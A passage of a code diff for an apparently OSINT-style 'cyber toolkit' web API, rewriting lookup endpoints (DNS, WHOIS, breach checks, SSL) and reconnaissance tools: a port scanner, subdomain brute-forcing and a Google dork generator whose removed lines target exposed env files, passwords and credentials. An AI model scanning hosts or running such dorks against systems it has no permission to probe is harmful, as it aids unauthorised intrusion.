@@ -682,608 +682,929 @@ async def username_search(input: ToolInput, request: Request, user: dict = Depen
 @api_router.post("/tools/email-lookup", response_model=ToolResult)
 async def email_lookup(input: ToolInput, request: Request, user: dict = Depends(get_optional_user)):
     await execute_tool("email-lookup", input.target, request, user)
-    
+    import dns.resolver
     email = input.target
     domain = email.split('@')[-1] if '@' in email else ''
-    results = {
-        "email": email,
-        "domain": domain,
-        "format_valid": bool(re.match(r'^[\w\.-]+@[\w\.-]+\.\w+$', email)),
-        "domain_mx": [],
-        "breach_check": "Use HaveIBeenPwned API with your key for real breach data"
-    }
-    try:
-        import dns.resolver
-        mx_records = dns.resolver.resolve(domain, 'MX')
-        results["domain_mx"] = [str(r.exchange) for r in mx_records]
-    except:
-        results["domain_mx"] = ["MX lookup requires dnspython"]
-    
+    format_valid = bool(re.match(r'^[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}$', email))
+    mx_records = []
+    if format_valid and domain:
+        try:
+            answers = dns.resolver.resolve(domain, 'MX')
+            mx_records = [{"priority": r.preference, "exchange": str(r.exchange).rstrip('.')} for r in answers]
+        except Exception:
+            pass
+    # Breach check
+    hibp_key = os.environ.get("HIBP_API_KEY")
+    breach_found = "unknown"
+    breaches = None
+    breach_note = "HIBP API key not configured"
+    if hibp_key:
+        try:
+            resp = requests.get(f"https://haveibeenpwned.com/api/v3/breachedaccount/{email}", headers={"hibp-api-key": hibp_key, "User-Agent": "YN-CyberToolkit"}, timeout=10)
+            if resp.status_code == 200:
+                breach_data = resp.json()
+                breach_found = True
+                breaches = [b["Name"] for b in breach_data]
+                breach_note = f"Found in {len(breaches)} known breaches"
+            elif resp.status_code == 404:
+                breach_found = False
+                breaches = []
+                breach_note = "No known breaches found"
+            else:
+                breach_note = f"HIBP API returned status {resp.status_code}"
+        except Exception as e:
+            breach_note = f"Breach check failed: {str(e)[:80]}"
+    # Risk scoring
+    risk_score = 50  # default unknown
+    if not format_valid:
+        risk_score = 80
+    elif breach_found is True:
+        risk_score = min(70 + len(breaches or []) * 5, 100)
+    elif breach_found is False:
+        risk_score = 15 if mx_records else 30
+    results = {"email": email, "domain": domain, "format_valid": format_valid, "mx_records": mx_records, "breach_found": breach_found, "breaches": breaches, "risk_score": risk_score, "notes": breach_note}
     return ToolResult(tool_name="email-lookup", target=email, status="completed", results=results)
 
 @api_router.post("/tools/phone-lookup", response_model=ToolResult)
 async def phone_lookup(input: ToolInput, request: Request, user: dict = Depends(get_optional_user)):
     await execute_tool("phone-lookup", input.target, request, user)
-    
+    import phonenumbers
     phone = input.target
-    results = {
-        "phone": phone,
-        "format_analysis": {
-            "has_country_code": phone.startswith('+'),
-            "digits_only": ''.join(filter(str.isdigit, phone)),
-            "length": len(''.join(filter(str.isdigit, phone)))
-        },
-        "note": "For carrier/location lookup, integrate with NumVerify or similar API"
-    }
+    results = {"phone": phone, "format_valid": False, "country_code": None, "region": None, "carrier": "unknown", "line_type": "unknown", "e164_format": None, "risk_score": 50, "risk_level": "medium", "notes": ""}
+    try:
+        parsed = phonenumbers.parse(phone, None if phone.startswith('+') else "US")
+        is_valid = phonenumbers.is_valid_number(parsed)
+        results["format_valid"] = is_valid
+        results["country_code"] = f"+{parsed.country_code}"
+        try:
+            from phonenumbers import geocoder, carrier as pn_carrier, number_type
+            results["region"] = geocoder.description_for_number(parsed, "en") or "unknown"
+            results["carrier"] = pn_carrier.name_for_number(parsed, "en") or "unknown"
+            nt = phonenumbers.number_type(parsed)
+            type_map = {0: "landline", 1: "mobile", 2: "landline", 3: "unknown", 5: "voip", 6: "unknown"}
+            results["line_type"] = type_map.get(nt, "unknown")
+        except Exception:
+            pass
+        results["e164_format"] = phonenumbers.format_number(parsed, phonenumbers.PhoneNumberFormat.E164) if is_valid else None
+        if is_valid:
+            results["risk_score"] = 15
+            results["risk_level"] = "low"
+            results["notes"] = "Valid phone number"
+            if results["line_type"] == "voip":
+                results["risk_score"] = 65
+                results["risk_level"] = "high"
+                results["notes"] = "VoIP number — may be temporary or disposable"
+        else:
+            results["risk_score"] = 60
+            results["risk_level"] = "medium"
+            results["notes"] = "Number format could not be validated"
+    except Exception as e:
+        results["notes"] = f"Parse error: {str(e)[:80]}"
+        results["risk_score"] = 50
+        results["risk_level"] = "medium"
     return ToolResult(tool_name="phone-lookup", target=phone, status="completed", results=results)
 
 @api_router.post("/tools/ip-lookup", response_model=ToolResult)
 async def ip_lookup(input: ToolInput, request: Request, user: dict = Depends(get_optional_user)):
     await execute_tool("ip-lookup", input.target, request, user)
-    
     ip = input.target
     try:
         response = requests.get(f"http://ip-api.com/json/{ip}", timeout=10)
         data = response.json()
-        results = {
-            "ip": ip,
-            "country": data.get("country"),
-            "region": data.get("regionName"),
-            "city": data.get("city"),
-            "zip": data.get("zip"),
-            "lat": data.get("lat"),
-            "lon": data.get("lon"),
-            "timezone": data.get("timezone"),
-            "isp": data.get("isp"),
-            "org": data.get("org"),
-            "as": data.get("as")
-        }
+        results = {"ip": ip, "country": data.get("country"), "region": data.get("regionName"), "city": data.get("city"), "zip": data.get("zip"), "lat": data.get("lat"), "lon": data.get("lon"), "timezone": data.get("timezone"), "isp": data.get("isp"), "org": data.get("org"), "as_info": data.get("as")}
     except Exception as e:
         results = {"error": str(e)}
-    
     return ToolResult(tool_name="ip-lookup", target=ip, status="completed", results=results)
 
 @api_router.post("/tools/whois-lookup", response_model=ToolResult)
 async def whois_lookup(input: ToolInput, request: Request, user: dict = Depends(get_optional_user)):
     await execute_tool("whois-lookup", input.target, request, user)
-    
-    domain = input.target
+    import whois as pywhois
+    domain = input.target.strip().lower()
     try:
-        result = subprocess.run(['whois', domain], capture_output=True, text=True, timeout=30)
-        whois_data = result.stdout[:10000]
-        parsed = {"raw": whois_data, "registrar": None, "creation_date": None, "expiration_date": None, "name_servers": []}
-        for line in whois_data.split('\n'):
-            lower = line.lower()
-            if 'registrar:' in lower:
-                parsed["registrar"] = line.split(':')[-1].strip()
-            elif 'creation date' in lower or 'created' in lower:
-                parsed["creation_date"] = line.split(':')[-1].strip()
-            elif 'expir' in lower:
-                parsed["expiration_date"] = line.split(':')[-1].strip()
-            elif 'name server' in lower:
-                parsed["name_servers"].append(line.split(':')[-1].strip())
-        results = parsed
+        w = pywhois.whois(domain)
+        results = {
+            "domain": domain,
+            "registrar": w.registrar,
+            "creation_date": str(w.creation_date[0] if isinstance(w.creation_date, list) else w.creation_date) if w.creation_date else None,
+            "expiration_date": str(w.expiration_date[0] if isinstance(w.expiration_date, list) else w.expiration_date) if w.expiration_date else None,
+            "updated_date": str(w.updated_date[0] if isinstance(w.updated_date, list) else w.updated_date) if w.updated_date else None,
+            "name_servers": list(w.name_servers) if w.name_servers else [],
+            "status": list(w.status) if isinstance(w.status, list) else ([w.status] if w.status else []),
+            "registrant": w.org or w.name or "REDACTED",
+            "country": w.country,
+        }
     except Exception as e:
-        results = {"error": str(e), "note": "WHOIS requires whois CLI tool"}
-    
+        results = {"domain": domain, "error": str(e)}
     return ToolResult(tool_name="whois-lookup", target=domain, status="completed", results=results)
 
 @api_router.post("/tools/dns-lookup", response_model=ToolResult)
 async def dns_lookup(input: ToolInput, request: Request, user: dict = Depends(get_optional_user)):
     await execute_tool("dns-lookup", input.target, request, user)
-    
-    domain = input.target
-    results = {"domain": domain, "records": {}}
-    record_types = ['A', 'AAAA', 'MX', 'NS', 'TXT', 'CNAME', 'SOA']
-    for rtype in record_types:
+    import dns.resolver
+    domain = input.target.strip()
+    records = {}
+    for rtype in ['A', 'AAAA', 'MX', 'NS', 'TXT', 'CNAME', 'SOA']:
         try:
-            if rtype == 'A':
-                ip = socket.gethostbyname(domain)
-                results["records"][rtype] = [ip]
+            answers = dns.resolver.resolve(domain, rtype)
+            if rtype == 'SOA':
+                soa = answers[0]
+                records[rtype] = {"mname": str(soa.mname), "rname": str(soa.rname), "serial": soa.serial, "refresh": soa.refresh, "retry": soa.retry, "expire": soa.expire, "minimum": soa.minimum}
+            elif rtype == 'MX':
+                records[rtype] = [{"priority": r.preference, "exchange": str(r.exchange).rstrip('.')} for r in answers]
             else:
-                results["records"][rtype] = [f"Use dnspython for {rtype} records"]
-        except:
-            results["records"][rtype] = []
-    
+                records[rtype] = [str(r).rstrip('.').strip('"') for r in answers]
+        except (dns.resolver.NoAnswer, dns.resolver.NXDOMAIN, dns.resolver.NoNameservers):
+            records[rtype] = []
+        except dns.resolver.Timeout:
+            records[rtype] = []
+        except Exception:
+            records[rtype] = []
+    results = {"domain": domain, "records": records}
     return ToolResult(tool_name="dns-lookup", target=domain, status="completed", results=results)
 
 @api_router.post("/tools/subdomain-enum", response_model=ToolResult)
 async def subdomain_enumeration(input: ToolInput, request: Request, user: dict = Depends(get_optional_user)):
     await execute_tool("subdomain-enum", input.target, request, user)
-    
-    domain = input.target
-    common_subs = ['www', 'mail', 'ftp', 'admin', 'blog', 'dev', 'staging', 'api', 'app', 'test', 'portal', 'shop', 'store', 'cdn', 'static', 'assets', 'img', 'images', 'docs', 'wiki']
-    results = {"domain": domain, "subdomains": []}
-    
-    for sub in common_subs[:10]:
+    import dns.resolver
+    domain = input.target.strip()
+    wordlist = ['www', 'mail', 'ftp', 'admin', 'blog', 'dev', 'staging', 'api', 'app', 'test', 'portal', 'shop', 'store', 'cdn', 'static', 'assets', 'img', 'images', 'docs', 'wiki', 'm', 'mobile', 'beta', 'vpn', 'remote', 'webmail', 'ns1', 'ns2', 'smtp', 'pop', 'imap', 'git', 'jenkins', 'jira', 'confluence', 'grafana', 'monitor', 'status']
+    found = []
+    seen = set()
+    for sub in wordlist:
+        full = f"{sub}.{domain}"
+        if full in seen:
+            continue
+        seen.add(full)
         try:
-            full = f"{sub}.{domain}"
-            ip = socket.gethostbyname(full)
-            results["subdomains"].append({"subdomain": full, "ip": ip, "status": "found"})
-        except:
+            resolver = dns.resolver.Resolver()
+            resolver.timeout = 2
+            resolver.lifetime = 2
+            answers = resolver.resolve(full, 'A')
+            ips = [str(r) for r in answers]
+            found.append({"subdomain": full, "ip": ips[0] if ips else None, "all_ips": ips, "status": "found"})
+        except Exception:
             pass
-    
+    results = {"domain": domain, "subdomains": found, "total_found": len(found), "total_checked": len(wordlist)}
     return ToolResult(tool_name="subdomain-enum", target=domain, status="completed", results=results)
+
+# ========== URL VALIDATION HELPER ==========
+def _validate_url(raw: str) -> dict:
+    """Validate and normalize URL input. Returns dict with 'url' or 'error'."""
+    from urllib.parse import urlparse
+    raw = raw.strip()
+    if ' ' in raw or any(d in raw.lower() for d in ['intitle:', 'inurl:', 'site:', 'filetype:']):
+        return {"error": "Invalid URL — this looks like a search query, not a website URL", "input": raw}
+    if not raw.startswith('http'):
+        raw = f"https://{raw}"
+    parsed = urlparse(raw)
+    if not parsed.netloc or '.' not in parsed.netloc:
+        return {"error": "Invalid domain format", "input": raw}
+    return {"url": raw}
 
 @api_router.post("/tools/http-headers", response_model=ToolResult)
 async def http_headers_analysis(input: ToolInput, request: Request, user: dict = Depends(get_optional_user)):
     await execute_tool("http-headers", input.target, request, user)
-    
-    url = input.target if input.target.startswith('http') else f"https://{input.target}"
+    validated = _validate_url(input.target)
+    if "error" in validated:
+        return ToolResult(tool_name="http-headers", target=input.target, status="error", results=validated)
+    url = validated["url"]
     try:
-        response = requests.head(url, timeout=10, allow_redirects=True)
+        response = requests.get(url, timeout=10, allow_redirects=True, headers={"User-Agent": "YN-CyberToolkit/2.0"})
         headers = dict(response.headers)
         security_headers = {
             "X-Content-Type-Options": headers.get("X-Content-Type-Options", "MISSING"),
             "X-Frame-Options": headers.get("X-Frame-Options", "MISSING"),
             "X-XSS-Protection": headers.get("X-XSS-Protection", "MISSING"),
             "Strict-Transport-Security": headers.get("Strict-Transport-Security", "MISSING"),
-            "Content-Security-Policy": headers.get("Content-Security-Policy", "MISSING")[:200] if headers.get("Content-Security-Policy") else "MISSING"
+            "Content-Security-Policy": (headers.get("Content-Security-Policy", "MISSING"))[:200] if headers.get("Content-Security-Policy") else "MISSING",
+            "Referrer-Policy": headers.get("Referrer-Policy", "MISSING"),
+            "Permissions-Policy": headers.get("Permissions-Policy", "MISSING"),
         }
-        results = {"url": url, "headers": headers, "security_analysis": security_headers}
-    except Exception as e:
-        results = {"error": str(e)}
-    
+        missing = sum(1 for v in security_headers.values() if v == "MISSING")
+        grade = "A" if missing <= 1 else "B" if missing <= 3 else "C" if missing <= 5 else "D"
+        results = {"url": url, "status_code": response.status_code, "headers": headers, "security_analysis": security_headers, "security_grade": grade, "missing_headers": missing}
+    except requests.exceptions.RequestException as e:
+        results = {"url": url, "error": str(e)[:200]}
     return ToolResult(tool_name="http-headers", target=url, status="completed", results=results)
 
 @api_router.post("/tools/tech-detect", response_model=ToolResult)
 async def website_tech_detection(input: ToolInput, request: Request, user: dict = Depends(get_optional_user)):
     await execute_tool("tech-detect", input.target, request, user)
-    
-    url = input.target if input.target.startswith('http') else f"https://{input.target}"
+    validated = _validate_url(input.target)
+    if "error" in validated:
+        return ToolResult(tool_name="tech-detect", target=input.target, status="error", results=validated)
+    url = validated["url"]
     try:
-        response = requests.get(url, timeout=10)
-        html = response.text[:50000]
+        response = requests.get(url, timeout=10, headers={"User-Agent": "YN-CyberToolkit/2.0"})
+        html = response.text[:50000].lower()
         headers = dict(response.headers)
-        
         technologies = []
-        checks = [
-            ("WordPress", ["wp-content", "wp-includes"]),
-            ("React", ["react", "_react"]),
-            ("Vue.js", ["vue", "v-if", "v-for"]),
-            ("Angular", ["ng-", "angular"]),
-            ("jQuery", ["jquery"]),
-            ("Bootstrap", ["bootstrap"]),
-            ("Tailwind", ["tailwind"]),
-            ("Next.js", ["_next", "next"]),
-            ("Laravel", ["laravel"]),
-            ("Django", ["csrfmiddlewaretoken"]),
-        ]
-        
+        checks = [("WordPress", ["wp-content", "wp-includes"]), ("React", ["react", "_react", "react-dom"]), ("Vue.js", ["vue", "v-if", "v-for"]), ("Angular", ["ng-", "angular"]), ("jQuery", ["jquery"]), ("Bootstrap", ["bootstrap"]), ("Tailwind", ["tailwind"]), ("Next.js", ["_next", "next"]), ("Nuxt.js", ["nuxt", "__nuxt"]), ("Svelte", ["svelte"]), ("Laravel", ["laravel"]), ("Django", ["csrfmiddlewaretoken"]), ("Express", ["x-powered-by"]), ("Cloudflare", ["cloudflare"]), ("Google Analytics", ["google-analytics", "gtag"])]
         for tech, patterns in checks:
             for p in patterns:
-                if p.lower() in html.lower():
+                if p.lower() in html or p.lower() in str(headers).lower():
                     technologies.append(tech)
                     break
-        
-        results = {"url": url, "technologies": list(set(technologies)), "server": headers.get("server", "Unknown")}
-    except Exception as e:
-        results = {"error": str(e)}
-    
+        results = {"url": url, "technologies": list(set(technologies)), "server": headers.get("server", "Unknown"), "powered_by": headers.get("x-powered-by", "Unknown")}
+    except requests.exceptions.RequestException as e:
+        results = {"url": url, "technologies": [], "status": "failed", "reason": str(e)[:200]}
     return ToolResult(tool_name="tech-detect", target=url, status="completed", results=results)
 
 @api_router.post("/tools/port-scan", response_model=ToolResult)
 async def port_scanner(input: ToolInput, request: Request, user: dict = Depends(get_optional_user)):
     await execute_tool("port-scan", input.target, request, user)
-    
-    host = input.target
+    # Extract host — strip prefixes like "scan", "check"
+    raw = input.target.strip()
+    words = raw.split()
+    host = words[-1] if words else raw  # take last word as the actual host
+    for w in words:
+        if re.match(r'^[\d\.]+$', w) or '.' in w:
+            host = w
+            break
     common_ports = [21, 22, 23, 25, 53, 80, 110, 143, 443, 445, 993, 995, 3306, 3389, 5432, 8080, 8443]
     results = {"host": host, "open_ports": [], "closed_ports": []}
-    
     for port in common_ports:
         try:
             sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-            sock.settimeout(1)
+            sock.settimeout(1.5)
             result = sock.connect_ex((host, port))
             if result == 0:
-                results["open_ports"].append({"port": port, "service": get_service_name(port)})
+                results["open_ports"].append({"port": port, "service": get_service_name(port), "status": "open"})
             else:
                 results["closed_ports"].append(port)
             sock.close()
-        except:
+        except socket.gaierror:
+            return ToolResult(tool_name="port-scan", target=host, status="error", results={"error": f"DNS resolution failed for '{host}'", "host": host})
+        except Exception:
             results["closed_ports"].append(port)
-    
+    results["total_open"] = len(results["open_ports"])
+    results["total_scanned"] = len(common_ports)
     return ToolResult(tool_name="port-scan", target=host, status="completed", results=results)
 
 @api_router.post("/tools/reverse-dns", response_model=ToolResult)
 async def reverse_dns_lookup(input: ToolInput, request: Request, user: dict = Depends(get_optional_user)):
     await execute_tool("reverse-dns", input.target, request, user)
-    
-    ip = input.target
+    ip = input.target.strip()
+    results = {"ip": ip, "hostname": None, "aliases": [], "addresses": [], "geo": None}
     try:
-        hostname = socket.gethostbyaddr(ip)
-        results = {"ip": ip, "hostname": hostname[0], "aliases": hostname[1], "addresses": hostname[2]}
+        hostname_info = socket.gethostbyaddr(ip)
+        results["hostname"] = hostname_info[0]
+        results["aliases"] = list(hostname_info[1])
+        results["addresses"] = list(hostname_info[2])
     except Exception as e:
-        results = {"ip": ip, "error": str(e)}
-    
+        results["hostname"] = f"No reverse record: {str(e)[:60]}"
+    try:
+        geo_resp = requests.get(f"http://ip-api.com/json/{ip}", timeout=5)
+        if geo_resp.status_code == 200:
+            geo = geo_resp.json()
+            results["geo"] = {"country": geo.get("country"), "region": geo.get("regionName"), "city": geo.get("city"), "isp": geo.get("isp"), "org": geo.get("org")}
+    except Exception:
+        results["geo"] = None
     return ToolResult(tool_name="reverse-dns", target=ip, status="completed", results=results)
 
 @api_router.post("/tools/mac-lookup", response_model=ToolResult)
 async def mac_lookup(input: ToolInput, request: Request, user: dict = Depends(get_optional_user)):
     await execute_tool("mac-lookup", input.target, request, user)
-    
-    mac = input.target.replace(':', '').replace('-', '').upper()[:6]
-    results = {"mac": input.target, "oui": mac, "note": "Integrate with macvendors.com API for vendor lookup", "vendor": "Unknown - API integration needed"}
-    return ToolResult(tool_name="mac-lookup", target=input.target, status="completed", results=results)
+    raw_mac = input.target
+    mac_clean = raw_mac.replace(':', '').replace('-', '').replace('.', '').upper()
+    oui = mac_clean[:6]
+    vendor = "Unknown"
+    try:
+        resp = requests.get(f"https://api.macvendors.com/{oui}", timeout=5, headers={"User-Agent": "YN-CyberToolkit"})
+        if resp.status_code == 200:
+            vendor = resp.text.strip()
+        elif resp.status_code == 404:
+            vendor = "Not found in database"
+    except Exception:
+        vendor = "Lookup failed"
+    results = {"mac": raw_mac, "oui": oui, "vendor": vendor, "normalized": ':'.join(mac_clean[i:i+2] for i in range(0, min(len(mac_clean), 12), 2))}
+    return ToolResult(tool_name="mac-lookup", target=raw_mac, status="completed", results=results)
 
 @api_router.post("/tools/email-breach", response_model=ToolResult)
 async def email_breach_check(input: ToolInput, request: Request, user: dict = Depends(get_optional_user)):
     await execute_tool("email-breach", input.target, request, user)
-    
     email = input.target
-    results = {
-        "email": email,
-        "note": "For real breach data, integrate HaveIBeenPwned API",
-        "placeholder_breaches": ["Example breach detection - API integration needed"],
-        "recommendation": "Enable 2FA and use unique passwords"
-    }
+    hibp_key = os.environ.get("HIBP_API_KEY")
+    if hibp_key:
+        try:
+            resp = requests.get(f"https://haveibeenpwned.com/api/v3/breachedaccount/{email}", headers={"hibp-api-key": hibp_key, "User-Agent": "YN-CyberToolkit"}, timeout=10)
+            if resp.status_code == 200:
+                breach_data = resp.json()
+                results = {"email": email, "breached": True, "count": len(breach_data), "breaches": [{"name": b["Name"], "date": b.get("BreachDate"), "data_classes": b.get("DataClasses", [])} for b in breach_data[:20]], "risk_score": min(70 + len(breach_data) * 5, 100), "recommendation": "Change passwords immediately and enable 2FA"}
+            elif resp.status_code == 404:
+                results = {"email": email, "breached": False, "count": 0, "breaches": [], "risk_score": 10, "recommendation": "No known breaches. Keep using strong unique passwords."}
+            else:
+                results = {"email": email, "breached": "unknown", "count": 0, "breaches": None, "risk_score": 50, "recommendation": f"HIBP API returned status {resp.status_code}"}
+        except Exception as e:
+            results = {"email": email, "breached": "unknown", "error": str(e)[:100], "risk_score": 50}
+    else:
+        # Password hash check via k-anonymity (no API key needed)
+        results = {"email": email, "breached": "unknown", "count": 0, "breaches": None, "risk_score": 50, "recommendation": "HIBP API key not configured. Add HIBP_API_KEY to .env for real breach data."}
     return ToolResult(tool_name="email-breach", target=email, status="completed", results=results)
 
 @api_router.post("/tools/metadata-extractor", response_model=ToolResult)
 async def metadata_extractor(input: ToolInput, request: Request, user: dict = Depends(get_optional_user)):
     await execute_tool("metadata-extractor", input.target, request, user)
-    
-    url = input.target if input.target.startswith('http') else f"https://{input.target}"
+    validated = _validate_url(input.target)
+    if "error" in validated:
+        return ToolResult(tool_name="metadata-extractor", target=input.target, status="error", results=validated)
+    url = validated["url"]
     try:
-        response = requests.get(url, timeout=10)
-        html = response.text[:20000]
-        
-        title = re.search(r'<title[^>]*>([^<]+)</title>', html, re.I)
-        description = re.search(r'<meta[^>]*name=["\']description["\'][^>]*content=["\']([^"\']+)["\']', html, re.I)
-        og_image = re.search(r'<meta[^>]*property=["\']og:image["\'][^>]*content=["\']([^"\']+)["\']', html, re.I)
-        
-        results = {
-            "url": url,
-            "title": title.group(1) if title else None,
-            "description": description.group(1) if description else None,
-            "og_image": og_image.group(1) if og_image else None,
-            "content_type": response.headers.get('content-type'),
-            "content_length": response.headers.get('content-length'),
-            "last_modified": response.headers.get('last-modified')
-        }
-    except Exception as e:
-        results = {"error": str(e)}
-    
+        response = requests.get(url, timeout=10, headers={"User-Agent": "YN-CyberToolkit/2.0"})
+        soup = BeautifulSoup(response.text[:30000], 'html.parser')
+        title_tag = soup.find('title')
+        desc_tag = soup.find('meta', attrs={'name': 'description'})
+        og_img = soup.find('meta', attrs={'property': 'og:image'})
+        og_title = soup.find('meta', attrs={'property': 'og:title'})
+        results = {"url": url, "title": title_tag.get_text().strip() if title_tag else None, "description": desc_tag['content'] if desc_tag and desc_tag.get('content') else None, "og_image": og_img['content'] if og_img and og_img.get('content') else None, "og_title": og_title['content'] if og_title and og_title.get('content') else None, "content_type": response.headers.get('content-type'), "content_length": response.headers.get('content-length'), "last_modified": response.headers.get('last-modified'), "server": response.headers.get('server')}
+    except requests.exceptions.RequestException as e:
+        results = {"url": url, "error": str(e)[:200]}
     return ToolResult(tool_name="metadata-extractor", target=url, status="completed", results=results)
 
 @api_router.post("/tools/ssl-info", response_model=ToolResult)
 async def ssl_certificate_info(input: ToolInput, request: Request, user: dict = Depends(get_optional_user)):
     await execute_tool("ssl-info", input.target, request, user)
-    
-    import ssl
-    domain = input.target.replace('https://', '').replace('http://', '').split('/')[0]
+    import ssl as ssl_mod
+    from datetime import datetime as dt
+    domain = input.target.replace('https://', '').replace('http://', '').split('/')[0].strip()
     try:
-        context = ssl.create_default_context()
+        context = ssl_mod.create_default_context()
         with socket.create_connection((domain, 443), timeout=10) as sock:
             with context.wrap_socket(sock, server_hostname=domain) as ssock:
                 cert = ssock.getpeercert()
-                results = {
-                    "domain": domain,
-                    "issuer": dict(x[0] for x in cert.get('issuer', [])),
-                    "subject": dict(x[0] for x in cert.get('subject', [])),
-                    "valid_from": cert.get('notBefore'),
-                    "valid_until": cert.get('notAfter'),
-                    "serial_number": cert.get('serialNumber'),
-                    "san": [x[1] for x in cert.get('subjectAltName', [])]
-                }
+                issuer = dict(x[0] for x in cert.get('issuer', []))
+                subject = dict(x[0] for x in cert.get('subject', []))
+                not_before = cert.get('notBefore', '')
+                not_after = cert.get('notAfter', '')
+                sans = [x[1] for x in cert.get('subjectAltName', [])]
+                # Validity analysis
+                validity_status = "valid"
+                risk_flags = []
+                try:
+                    exp_date = dt.strptime(not_after, "%b %d %H:%M:%S %Y %Z")
+                    if exp_date < dt.now():
+                        validity_status = "expired"
+                        risk_flags.append("Certificate has expired")
+                    elif (exp_date - dt.now()).days < 30:
+                        validity_status = "expiring_soon"
+                        risk_flags.append(f"Certificate expires in {(exp_date - dt.now()).days} days")
+                except Exception:
+                    pass
+                # Security grade
+                grade = "A"
+                if validity_status == "expired":
+                    grade = "F"
+                elif validity_status == "expiring_soon":
+                    grade = "B"
+                if not sans:
+                    risk_flags.append("No Subject Alternative Names")
+                    grade = "C" if grade == "A" else grade
+                results = {"domain": domain, "issuer": issuer.get("organizationName", str(issuer)), "subject": subject.get("commonName", str(subject)), "validity": {"from": not_before, "until": not_after, "status": validity_status}, "security_grade": grade, "risk_flags": risk_flags, "san": {"count": len(sans), "top_10": sans[:10]}, "serial_number": cert.get('serialNumber')}
     except Exception as e:
-        results = {"domain": domain, "error": str(e)}
-    
+        results = {"domain": domain, "error": str(e)[:200]}
     return ToolResult(tool_name="ssl-info", target=domain, status="completed", results=results)
 
 @api_router.post("/tools/wayback", response_model=ToolResult)
 async def wayback_machine_lookup(input: ToolInput, request: Request, user: dict = Depends(get_optional_user)):
     await execute_tool("wayback", input.target, request, user)
-    
-    url = input.target
+    url = input.target.strip()
+    if not url.startswith('http'):
+        url = f"https://{url}"
     try:
         response = requests.get(f"https://archive.org/wayback/available?url={url}", timeout=10)
         data = response.json()
         snapshots = data.get("archived_snapshots", {})
-        results = {
-            "url": url,
-            "available": bool(snapshots),
-            "closest_snapshot": snapshots.get("closest", {}),
-            "archive_url": snapshots.get("closest", {}).get("url")
-        }
+        closest = snapshots.get("closest", {})
+        results = {"url": url, "available": closest.get("available", False), "closest_snapshot": {"timestamp": closest.get("timestamp"), "archive_url": closest.get("url")} if closest else None}
     except Exception as e:
-        results = {"error": str(e)}
-    
+        results = {"url": url, "error": str(e)[:200]}
     return ToolResult(tool_name="wayback", target=url, status="completed", results=results)
 
 @api_router.post("/tools/robots-sitemap", response_model=ToolResult)
 async def robots_sitemap_analyzer(input: ToolInput, request: Request, user: dict = Depends(get_optional_user)):
     await execute_tool("robots-sitemap", input.target, request, user)
-    
-    domain = input.target if input.target.startswith('http') else f"https://{input.target}"
-    results = {"domain": domain, "robots": None, "sitemap": None}
-    
+    domain = input.target.strip()
+    if not domain.startswith('http'):
+        domain = f"https://{domain}"
+    domain = domain.rstrip('/')
+    robots_result = {"exists": False, "url": f"{domain}/robots.txt", "has_disallow": False, "sitemap_refs": []}
+    sitemap_result = {"exists": False, "url": None}
     try:
-        robots = requests.get(f"{domain}/robots.txt", timeout=10)
-        if robots.status_code == 200:
-            results["robots"] = {"exists": True, "content": robots.text[:3000], "disallowed": [l for l in robots.text.split('\n') if l.lower().startswith('disallow')]}
-    except:
-        results["robots"] = {"exists": False}
-    
-    try:
-        sitemap = requests.get(f"{domain}/sitemap.xml", timeout=10)
-        if sitemap.status_code == 200:
-            results["sitemap"] = {"exists": True, "size": len(sitemap.text)}
-    except:
-        results["sitemap"] = {"exists": False}
-    
+        r = requests.get(f"{domain}/robots.txt", timeout=8, headers={"User-Agent": "YN-CyberToolkit/2.0"})
+        if r.status_code == 200 and len(r.text) > 10:
+            robots_result["exists"] = True
+            robots_result["has_disallow"] = "disallow" in r.text.lower()
+            for line in r.text.split('\n'):
+                if line.strip().lower().startswith('sitemap:'):
+                    robots_result["sitemap_refs"].append(line.split(':', 1)[-1].strip())
+            robots_result["content_preview"] = r.text[:1500]
+    except Exception:
+        pass
+    for sm_path in ["/sitemap.xml", "/sitemap_index.xml"]:
+        try:
+            r = requests.get(f"{domain}{sm_path}", timeout=8, headers={"User-Agent": "YN-CyberToolkit/2.0"})
+            if r.status_code == 200 and ('<?xml' in r.text[:100] or '<urlset' in r.text[:500] or '<sitemapindex' in r.text[:500]):
+                sitemap_result["exists"] = True
+                sitemap_result["url"] = f"{domain}{sm_path}"
+                sitemap_result["size_bytes"] = len(r.text)
+                break
+        except Exception:
+            pass
+    results = {"domain": domain, "robots": robots_result, "sitemap": sitemap_result}
     return ToolResult(tool_name="robots-sitemap", target=domain, status="completed", results=results)
 
 @api_router.post("/tools/google-dorks", response_model=ToolResult)
 async def google_dorks_generator(input: ToolInput, request: Request, user: dict = Depends(get_optional_user)):
     await execute_tool("google-dorks", input.target, request, user)
-    
-    target = input.target
-    dorks = [
-        f'site:{target}', f'site:{target} filetype:pdf', f'site:{target} filetype:doc',
-        f'site:{target} inurl:admin', f'site:{target} inurl:login', f'site:{target} inurl:backup',
-        f'site:{target} intitle:"index of"', f'site:{target} ext:sql', f'site:{target} ext:env',
-        f'"{target}" password', f'"{target}" credentials', f'site:{target} inurl:api'
-    ]
-    results = {"target": target, "dorks": dorks}
+    target = input.target.strip()
+    categories = {
+        "seo_analysis": [f'site:{target}', f'site:{target} intext:"about"', f'site:{target} intext:"contact"', f'site:{target} intext:"team"'],
+        "public_files": [f'site:{target} filetype:pdf', f'site:{target} filetype:doc', f'site:{target} filetype:xlsx', f'site:{target} filetype:pptx'],
+        "index_visibility": [f'site:{target} intitle:"index of"', f'site:{target} inurl:files', f'site:{target} inurl:downloads'],
+        "api_surface": [f'site:{target} inurl:api', f'site:{target} inurl:docs', f'site:{target} inurl:swagger', f'site:{target} inurl:graphql'],
+    }
+    results = {"target": target, "categories": categories, "total_dorks": sum(len(v) for v in categories.values()), "summary": {"risk_level": "low", "purpose": "search intelligence — safe OSINT reconnaissance"}}
     return ToolResult(tool_name="google-dorks", target=target, status="completed", results=results)
 
 @api_router.post("/tools/link-extractor", response_model=ToolResult)
 async def link_extractor(input: ToolInput, request: Request, user: dict = Depends(get_optional_user)):
     await execute_tool("link-extractor", input.target, request, user)
-    
-    url = input.target if input.target.startswith('http') else f"https://{input.target}"
+    from urllib.parse import urljoin, urlparse
+    validated = _validate_url(input.target)
+    if "error" in validated:
+        return ToolResult(tool_name="link-extractor", target=input.target, status="error", results=validated)
+    url = validated["url"]
     try:
-        response = requests.get(url, timeout=10)
-        links = re.findall(r'href=["\']([^"\']+)["\']', response.text)
-        internal = [l for l in links if input.target in l or l.startswith('/')]
